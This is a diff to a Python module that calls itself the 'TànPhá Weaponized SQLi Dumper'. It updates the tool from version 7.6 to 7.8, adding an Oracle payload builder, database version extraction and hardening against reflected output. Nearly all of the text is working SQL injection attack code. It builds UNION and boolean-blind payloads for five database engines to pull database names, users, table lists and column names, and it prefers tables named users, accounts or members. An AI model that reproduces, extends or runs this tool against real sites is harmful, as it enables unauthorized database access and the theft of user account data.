@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""TànPhá V7.6 — Weaponized SQLi Dumper (Canary Test Anti-Reflection)."""
+"""TànPhá V7.8 — Weaponized SQLi Dumper (Oracle + Anti-Reflection Hardened)."""
 
 import html
 import random
@@ -19,10 +19,12 @@ from network.config import EvasionLevel
 # ============================================================
 class PayloadBuilder:
     name = "base"
+    needs_dual = False
     def length_sql(self, sub): raise NotImplementedError
     def char_sql(self, sub, pos): raise NotImplementedError
     def db_sql(self): raise NotImplementedError
     def user_sql(self): raise NotImplementedError
+    def version_sql(self): raise NotImplementedError
     def tables_agg_sql(self): raise NotImplementedError
     def columns_agg_sql(self, table): raise NotImplementedError
     def cell_sql(self, table, column, row_idx): raise NotImplementedError
@@ -34,6 +36,7 @@ class MySQLBuilder(PayloadBuilder):
     def char_sql(self, sub, pos): return f"ASCII(SUBSTRING(({sub}),{pos},1))"
     def db_sql(self): return "database()"
     def user_sql(self): return "user()"
+    def version_sql(self): return "version()"
     def tables_agg_sql(self): return "(SELECT group_concat(table_name SEPARATOR 0x7c7c7c) FROM information_schema.tables WHERE table_schema=database())"
     def columns_agg_sql(self, table):
         return f"(SELECT group_concat(column_name SEPARATOR 0x7c7c7c) FROM information_schema.columns WHERE table_schema=database() AND table_name=0x{table.encode().hex()})"
@@ -47,6 +50,7 @@ class PostgreSQLBuilder(PayloadBuilder):
     def char_sql(self, sub, pos): return f"ASCII(SUBSTRING(CAST(({sub}) AS TEXT),{pos},1))"
     def db_sql(self): return "current_database()"
     def user_sql(self): return "current_user"
+    def version_sql(self): return "version()"
     def tables_agg_sql(self):
         return "(SELECT string_agg(table_name::text, '|||') FROM information_schema.tables WHERE table_schema='public')"
     def columns_agg_sql(self, table):
@@ -61,6 +65,7 @@ class MSSQLBuilder(PayloadBuilder):
     def char_sql(self, sub, pos): return f"ASCII(SUBSTRING(CAST(({sub}) AS NVARCHAR(MAX)),{pos},1))"
     def db_sql(self): return "DB_NAME()"
     def user_sql(self): return "SYSTEM_USER"
+    def version_sql(self): return "@@version"
     def tables_agg_sql(self):
         return "(SELECT STRING_AGG(name, '|||') FROM sys.tables)"
     def columns_agg_sql(self, table):
@@ -75,6 +80,7 @@ class SQLiteBuilder(PayloadBuilder):
     def char_sql(self, sub, pos): return f"UNICODE(SUBSTR(({sub}),{pos},1))"
     def db_sql(self): return "'main'"
     def user_sql(self): return "'sqlite'"
+    def version_sql(self): return "sqlite_version()"
     def tables_agg_sql(self):
         return "(SELECT group_concat(name, '|||') FROM sqlite_master WHERE type='table')"
     def columns_agg_sql(self, table):
@@ -83,9 +89,34 @@ class SQLiteBuilder(PayloadBuilder):
         return f"(SELECT \"{column}\" FROM \"{table}\" LIMIT 1 OFFSET {row_idx})"
     def comment(self): return "-- -"
 
-BUILDERS = {"mysql": MySQLBuilder(), "postgresql": PostgreSQLBuilder(),
-            "mssql": MSSQLBuilder(), "sqlite": SQLiteBuilder()}
-FALLBACK_ORDER = ["postgresql", "mysql", "mssql", "sqlite"]
+class OracleBuilder(PayloadBuilder):
+    """Oracle SQLi: uses LISTAGG, user_tables, and FROM dual for standalone SELECT."""
+    name = "oracle"
+    needs_dual = True
+
+    def length_sql(self, sub): return f"LENGTH({sub})"
+    def char_sql(self, sub, pos): return f"ASCII(SUBSTR({sub}, {pos}, 1))"
+    def db_sql(self): return "SYS_CONTEXT('USERENV', 'DB_NAME')"
+    def user_sql(self): return "USER"
+    def version_sql(self): return "(SELECT banner FROM v$version WHERE ROWNUM=1)"
+    def tables_agg_sql(self):
+        return "(SELECT LISTAGG(table_name, '|||') WITHIN GROUP (ORDER BY table_name) FROM user_tables)"
+    def columns_agg_sql(self, table):
+        return f"(SELECT LISTAGG(column_name, '|||') WITHIN GROUP (ORDER BY column_name) FROM user_tab_columns WHERE table_name='{table.upper()}')"
+    def cell_sql(self, table, column, row_idx):
+        if row_idx == 0:
+            return f"(SELECT {column} FROM {table} WHERE ROWNUM=1)"
+        return f"(SELECT {column} FROM (SELECT {column}, ROWNUM AS rn FROM {table}) WHERE rn={row_idx+1})"
+    def comment(self): return "-- -"
+
+BUILDERS = {
+    "mysql": MySQLBuilder(),
+    "postgresql": PostgreSQLBuilder(),
+    "mssql": MSSQLBuilder(),
+    "sqlite": SQLiteBuilder(),
+    "oracle": OracleBuilder(),
+}
+FALLBACK_ORDER = ["postgresql", "mysql", "oracle", "mssql", "sqlite"]
 
 # ============================================================
 # Core Dumper
@@ -103,7 +134,7 @@ class SQLiDumper:
     UNION_VARIANTS = [
         "UNION SELECT",
         "UNION ALL SELECT",
-        "UNION DISTINCT SELECT"
+        "UNION DISTINCT SELECT",
     ]
 
     def __init__(self, http_client, auth_checker, base_url, param, method="GET", timeout=20, dbms_hint=None):
@@ -159,7 +190,7 @@ class SQLiDumper:
         except Exception:
             return None
 
-    # ============ UNION PATH (ANTI-REFLECTION) ============
+    # ============ UNION PATH ============
     def _find_column_count(self, builder):
         prev_ok = True
         for n in range(1, 11):
@@ -175,9 +206,10 @@ class SQLiDumper:
         if false_r is None: return 0
         false_len = len(false_r.text)
         
+        dual = " FROM dual" if builder.needs_dual else ""
         for n in range(1, 11):
             nulls = ",".join(["NULL"] * n)
-            payload = f"{self.prefix} UNION SELECT {nulls} {builder.comment()}"
+            payload = f"{self.prefix} UNION SELECT {nulls}{dual} {builder.comment()}"
             r = self._send(payload)
             if r is None: continue
             if r.status_code < 400 and abs(len(r.text) - false_len) > 300:
@@ -185,13 +217,10 @@ class SQLiDumper:
         return 0
 
     def _test_union_execution(self, builder, variant, col_count, col_pos):
-        """Canary Test: Send ('MS' || '1' || 'ME'). Only passes if DB executes it."""
         ms = "TS" + str(random.randint(1000, 9999))
         me = "TE"
         
-        if builder.name == "postgresql":
-            wrapped = f"('{ms}' || '1' || '{me}')"
-        elif builder.name == "mysql":
+        if builder.name == "mysql":
             wrapped = f"concat('{ms}', '1', '{me}')"
         elif builder.name == "mssql":
             wrapped = f"('{ms}' + '1' + '{me}')"
@@ -200,7 +229,8 @@ class SQLiDumper:
             
         cols = ["NULL"] * col_count
         cols[col_pos] = wrapped
-        payload = f"{self.prefix} {variant} {','.join(cols)} {builder.comment()}"
+        dual = " FROM dual" if builder.needs_dual else ""
+        payload = f"{self.prefix} {variant} {','.join(cols)}{dual} {builder.comment()}"
         
         r = self._send(payload, use_hpp=False)
         if r is not None and r.status_code < 400:
@@ -242,12 +272,15 @@ class SQLiDumper:
             wrapped = f"concat('{ms}', COALESCE(CAST(({expr}) AS CHAR), 'NULL'), '{me}')"
         elif builder.name == "mssql":
             wrapped = f"('{ms}' + COALESCE(CAST(({expr}) AS NVARCHAR(MAX)), 'NULL') + '{me}')"
+        elif builder.name == "oracle":
+            wrapped = f"('{ms}' || COALESCE(TO_CHAR(({expr})), 'NULL') || '{me}')"
         else:
             wrapped = f"('{ms}' || COALESCE(CAST(({expr}) AS TEXT), 'NULL') || '{me}')"
         
         cols = ["NULL"] * col_count
         cols[col_pos] = wrapped
-        payload = f"{self.prefix} {variant} {','.join(cols)} {builder.comment()}"
+        dual = " FROM dual" if builder.needs_dual else ""
+        payload = f"{self.prefix} {variant} {','.join(cols)}{dual} {builder.comment()}"
         
         r = self._send(payload, use_hpp=self.use_hpp)
         if r is None: return None
@@ -260,10 +293,14 @@ class SQLiDumper:
         
         result = body[i + len(ms):j]
         
-        # Anti-reflection: if the result contains raw SQL keywords, it's reflected
-        if expr in result or "COALESCE" in result or "||" in result or "CAST" in result:
+        # Anti-reflection checks
+        if expr in result: return None
+        if any(kw in result for kw in ("COALESCE", "||", "CAST", "TO_CHAR", "concat")):
             return None
-            
+        # Oracle error detection
+        if "ORA-" in result or "ORA-" in result[:20]:
+            return None
+        
         return result
 
     def _dump_union(self, builder, variant, col_count, text_col):
@@ -271,25 +308,37 @@ class SQLiDumper:
         info = {}
         
         v = self._union_extract(builder, builder.db_sql(), variant, col_count, text_col)
-        if v: 
+        if v and v != "NULL":
             info["db"] = v
             print(f"    [+] db: {v!r}")
         
         v = self._union_extract(builder, builder.user_sql(), variant, col_count, text_col)
-        if v: 
+        if v and v != "NULL":
             info["user"] = v
             print(f"    [+] user: {v!r}")
         
+        # Version (best-effort)
+        try:
+            ver_expr = builder.version_sql()
+            v = self._union_extract(builder, ver_expr, variant, col_count, text_col)
+            if v and v != "NULL":
+                info["version"] = v
+                print(f"    [+] version: {v!r}")
+        except NotImplementedError:
+            pass
+        except Exception:
+            pass
+        
         v = self._union_extract(builder, builder.tables_agg_sql(), variant, col_count, text_col)
-        if v:
+        if v and v != "NULL":
             tables = [t for t in v.split("|||") if t][:self.MAX_TABLES]
             info["tables"] = tables
             print(f"    [+] tables: {tables}")
             
-            target = next((t for t in tables if t.lower() in ("users", "user", "accounts")), tables[0] if tables else None)
+            target = next((t for t in tables if t.lower().startswith(("users", "user", "accounts", "members"))), tables[0] if tables else None)
             if target:
                 v = self._union_extract(builder, builder.columns_agg_sql(target), variant, col_count, text_col)
-                if v:
+                if v and v != "NULL":
                     cols = [c for c in v.split("|||") if c][:self.MAX_COLUMNS]
                     info[f"columns_{target}"] = cols
                     print(f"    [+] {target}.columns: {cols}")
@@ -408,7 +457,7 @@ class SQLiDumper:
             tables = [t for t in ta.split("|||") if t][:self.MAX_TABLES]
             info["tables"] = tables
             print(f"    [+] tables: {tables}")
-            target = next((t for t in tables if t.lower() in ("users", "user", "accounts")), tables[0] if tables else None)
+            target = next((t for t in tables if t.lower().startswith(("users", "user", "accounts"))), tables[0] if tables else None)
             if target:
                 ca = self._extract_string(builder.columns_agg_sql(target), builder, self.MAX_COLS_AGG_LEN, f"{target}.columns")
                 if ca:
@@ -430,17 +479,18 @@ class SQLiDumper:
         builder = BUILDERS[builder_name]
         self.prefix = prefix
         self.evasion.db_type = builder_name
+        self.use_hpp = False  # Reset
         print(f"[*] Try {builder_name} (prefix={prefix!r})")
 
         # Step 1: Try UNION (fastest)
         variant, col_count, text_col = self._try_union(builder)
         if variant:
             info = self._dump_union(builder, variant, col_count, text_col)
-            if info and "db" in info:
+            if info:  # Any data is enough
                 return self._package(builder, info, "UNION_FAST")
             print(f"    [!] UNION worked but dump failed (reflection), falling back")
 
-        # Step 2: Boolean-blind (slow but reliable)
+        # Step 2: Boolean-blind
         print(f"[*] Falling back to boolean-blind (SLOW)...")
         if not self._capture_baseline(builder):
             print(f"[-] {builder_name}: boolean oracle failed")
@@ -471,7 +521,7 @@ class SQLiDumper:
 class SQLiDumperModule(BaseModule):
     name = "SQLiDumper"
     module_id = "sqli_dump"
-    version = "7.6 (canary-test)"
+    version = "7.8 (oracle-hardened)"
     vulnerability_class = "SQL_INJECTION"
     default_impact = "DATABASE_ACCESS"
     default_privilege = "LIMITED"
@@ -499,7 +549,7 @@ class SQLiDumperModule(BaseModule):
         return bool(context.target.base_url)
 
     def assess(self, context: TargetContext, scope_checker=None):
-        print("=== TànPhá SQLi Dumper v7.6 ===")
+        print("=== TànPhá SQLi Dumper v7.8 (Oracle) ===")
         params = self._param_candidates(context)
         methods = self._methods(context)
         tries = 0
